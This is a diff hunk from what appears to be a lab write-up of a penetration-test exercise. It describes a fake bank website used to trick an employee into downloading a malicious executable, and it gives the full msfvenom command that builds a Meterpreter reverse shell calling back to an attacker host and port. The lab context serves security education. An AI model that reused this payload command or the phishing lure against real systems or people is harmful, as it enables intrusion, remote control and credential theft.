@@ -34,7 +34,7 @@ LinkedIn also often allows you to access information like work email and the pho
 3.3.2	Weaponization (Phase 2)<br>
 We created a mock phishing website to trick one of the employees to download our malicious payload that gave us a reverse shell, granting access to the devices inside.<br>
 The payload that we transferred to the victim’s computer was a Meterpreter Reverse TCP Shell. This virus granted us privilege escalations in Windows devices easily and gave us access to many tools like screen sharing and password hash dumping. To generate this payload, we ran the command:<br>
-'$ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=192.168.50.50 LPORT=42069 -f exe -o /ICS_Vuln_Lab/PhishingWebsite/CoolCouchClub.exe'<br>
+`$ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=192.168.50.50 LPORT=42069 -f exe -o /ICS_Vuln_Lab/PhishingWebsite/CoolCouchClub.exe`
 Here, the 192.168.50.50 IP is my Kali device’s public IP and 42069 is the port that we will be listening on. Our payload was named ‘CoolCouchClub.exe’, which will make sense when you see the website further in the document.
 The plan for the website is for it to be a Bank website impersonation, telling the victim to download a malicious file for extra “Cool Features”.
 You can download the website we made and run it with:
